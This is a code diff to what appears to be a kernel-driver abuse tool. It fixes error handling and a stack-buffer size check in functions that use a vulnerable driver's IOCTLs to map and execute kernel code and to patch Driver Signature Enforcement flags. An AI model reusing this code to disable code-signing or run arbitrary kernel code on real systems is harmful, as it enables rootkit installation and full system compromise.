@@ -261,15 +261,17 @@ PVOID DbkpAllocateNonPagedMemory(
 
     inputBuffer.Size = Size;
 
-    NTSTATUS ntStatus = supCallDriver(DeviceHandle,
+    //
+    // supCallDriver returns BOOL (and sets the last error), NT_SUCCESS on it
+    // would always be true for a failure.
+    //
+    if (!supCallDriver(DeviceHandle,
         IOCTL_CE_ALLOCATEMEM_NONPAGED,
         &inputBuffer,
         sizeof(inputBuffer),
         &pvMemory,
-        sizeof(pvMemory));
-
-    if (!NT_SUCCESS(ntStatus)) {
-        SetLastError(RtlNtStatusToDosError(ntStatus));
+        sizeof(pvMemory)))
+    {
         pvMemory = NULL;
     }
     return pvMemory;
@@ -294,19 +296,12 @@ BOOL DbkpFreeMemory(
 
     inputBuffer.Address = Address;
 
-    NTSTATUS ntStatus = supCallDriver(DeviceHandle,
+    return supCallDriver(DeviceHandle,
         IOCTL_CE_FREEMEM,
         &inputBuffer,
         sizeof(inputBuffer),
         NULL,
         0);
-
-    if (!NT_SUCCESS(ntStatus)) {
-        SetLastError(RtlNtStatusToDosError(ntStatus));
-        return FALSE;
-    }
-
-    return TRUE;
 }
 
 /*
@@ -346,15 +341,13 @@ PVOID DbkpMapMemorySelf(
 
     *MdlAddress = NULL;
 
-    NTSTATUS ntStatus = supCallDriver(DeviceHandle,
+    if (!supCallDriver(DeviceHandle,
         IOCTL_CE_MAP_MEMORY,
         &inputBuffer,
         sizeof(inputBuffer),
         &outputBuffer,
-        sizeof(outputBuffer));
-
-    if (!NT_SUCCESS(ntStatus)) {
-        SetLastError(RtlNtStatusToDosError(ntStatus));
+        sizeof(outputBuffer)))
+    {
         return NULL;
     }
 
@@ -385,19 +378,12 @@ BOOL DbkpUnmapMemorySelf(
     inputBuffer.Mdl = Mdl;
     inputBuffer.Address = Address;
 
-    NTSTATUS ntStatus = supCallDriver(DeviceHandle,
+    return supCallDriver(DeviceHandle,
         IOCTL_CE_UNMAP_MEMORY,
         &inputBuffer,
         sizeof(inputBuffer),
         NULL,
         0);
-
-    if (!NT_SUCCESS(ntStatus)) {
-        SetLastError(RtlNtStatusToDosError(ntStatus));
-        return FALSE;
-    }
-
-    return TRUE;
 }
 
 /*
@@ -421,19 +407,12 @@ BOOL DbkpExecuteCodeAtAddress(
     inputBuffer.Address = Address;
     inputBuffer.Parameters = NULL;
 
-    NTSTATUS ntStatus = supCallDriver(DeviceHandle,
+    return supCallDriver(DeviceHandle,
         IOCTL_CE_EXECUTE_CODE,
         &inputBuffer,
         sizeof(inputBuffer),
         NULL,
         0);
-
-    if (!NT_SUCCESS(ntStatus)) {
-        SetLastError(RtlNtStatusToDosError(ntStatus));
-        return FALSE;
-    }
-
-    return TRUE;
 }
 
 /*
@@ -550,7 +529,7 @@ BOOL DbkMapDriver(
         HANDLE readyEventHandle = ScCreateReadyEvent(Context->ShellVersion, pvShellCode);
         if (readyEventHandle) {
 
-            DbkpMapAndExecuteCode(Context,
+            bSuccess = DbkpMapAndExecuteCode(Context,
                 pvShellCode,
                 ScSizeOf(Context->ShellVersion, NULL),
                 TRUE,
@@ -617,12 +596,9 @@ BOOL DbkControlDSE(
 
     FUNCTION_ENTER_MSG(__FUNCTION__);
 
-    RtlFillMemory(shellBuffer, sizeof(shellBuffer), 0xCC);
-    RtlCopyMemory(shellBuffer, BaseShellDSEFix, shellSize);
-
-    *(PULONG_PTR)&shellBuffer[0x2] = Address;
-    *(PULONG_PTR)&shellBuffer[0xC] = DSEValue;
-
+    //
+    // Check the size before copying, shellBuffer is a fixed size stack buffer.
+    //
     if (shellSize > SHELLCODE_SMALL) {
         supPrintfEvent(kduEventError,
             "[!] Patch code size 0x%llX exceeds limit 0x%lX, abort\r\n", shellSize, SHELLCODE_SMALL);
@@ -630,17 +606,24 @@ BOOL DbkControlDSE(
         return FALSE;
     }
 
+    RtlFillMemory(shellBuffer, sizeof(shellBuffer), 0xCC);
+    RtlCopyMemory(shellBuffer, BaseShellDSEFix, shellSize);
+
+    *(PULONG_PTR)&shellBuffer[0x2] = Address;
+    *(PULONG_PTR)&shellBuffer[0xC] = DSEValue;
+
     printf_s("[+] DSE flags (0x%p) new value to be written: %lX\r\n",
         (PVOID)Address,
         DSEValue);
 
-    if (DbkpMapAndExecuteCode(Context,
+    bResult = DbkpMapAndExecuteCode(Context,
         shellBuffer,
         (ULONG)shellSize,
         FALSE,
         NULL,
-        NULL))
-    {
+        NULL);
+
+    if (bResult) {
         supPrintfEvent(kduEventInformation,
             "[+] DSE patch executed successfully\r\n");
     }
